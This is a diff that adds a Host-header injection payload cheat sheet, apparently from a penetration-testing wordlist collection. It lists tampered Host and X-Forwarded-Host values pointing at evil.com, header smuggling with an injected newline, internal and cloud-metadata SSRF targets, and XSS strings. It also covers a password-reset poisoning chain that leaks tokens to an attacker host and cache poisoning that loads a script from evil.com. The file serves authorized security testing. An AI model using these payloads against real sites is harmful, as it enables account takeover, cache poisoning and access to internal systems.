@@ -1,0 +1,62 @@
+# Host Header Injection / Routing-Based Attacks
+# Reportable when the app uses the Host (or X-Forwarded-Host) to build links,
+# cache keys, or routing. Classic chain: password-reset email uses attacker Host
+# → victim clicks → token leaks. Authorized targets only.
+
+# ── Headers to tamper (send one, or combinations) ─────────────────────────────
+Host: evil.com
+Host: target.com
+X-Forwarded-Host: evil.com
+X-Host: evil.com
+X-Forwarded-Server: evil.com
+X-HTTP-Host-Override: evil.com
+Forwarded: host=evil.com
+X-Original-Host: evil.com
+
+# ── Duplicate / ambiguous Host (front-end vs back-end disagree) ───────────────
+Host: target.com
+Host: evil.com
+# or line-folded / absolute-URI request line:
+GET https://target.com/ HTTP/1.1
+Host: evil.com
+
+# ── Host override via absolute path + Host ────────────────────────────────────
+GET /password-reset HTTP/1.1
+Host: evil.com
+
+# ── Port / payload appended to real host (passes "startswith target.com") ─────
+Host: target.com:evil.com
+Host: target.com.evil.com
+Host: target.com@evil.com
+Host: target.com\nX-Injected: 1
+
+# ── 1. Password-reset poisoning (the money chain) ─────────────────────────────
+# POST /api/forgot-password  with  Host: evil.com  (or X-Forwarded-Host: evil.com)
+# If the reset email link becomes https://evil.com/reset?token=... → token theft.
+# Confirm: trigger reset for YOUR OWN test account, read where the link points.
+
+# ── 2. Web cache poisoning via Host/X-Forwarded-Host ──────────────────────────
+# If X-Forwarded-Host is reflected into an absolute URL (canonical, og:url, script src)
+# and the response is cached, poison it for all visitors:
+#   GET /  X-Forwarded-Host: evil.com  → cached page loads https://evil.com/x.js
+# See web_cache.txt
+
+# ── 3. Routing-based SSRF (Kettle "Cracking the Lens") ────────────────────────
+# Some front-ends route by Host — an internal Host value reaches internal apps:
+#   Host: localhost         Host: 192.168.0.1        Host: internal-admin
+#   Host: 169.254.169.254   (cloud metadata via routing)
+# Watch for different responses / timing / internal errors.
+
+# ── 4. Authentication / access bypass ─────────────────────────────────────────
+# Admin panels that trust Host/X-Forwarded-Host for "internal only":
+Host: localhost
+X-Forwarded-Host: localhost
+X-Forwarded-For: 127.0.0.1
+
+# ── 5. Reflected Host in response (XSS / link hijack) ─────────────────────────
+Host: "><script>alert(document.domain)</script>
+X-Forwarded-Host: "><img src=x onerror=alert(1)>
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# curl -s https://target/ -H 'X-Forwarded-Host: evil.com' | grep -i evil.com
+# For reset poisoning: always test on your own account; never trigger real users' resets.
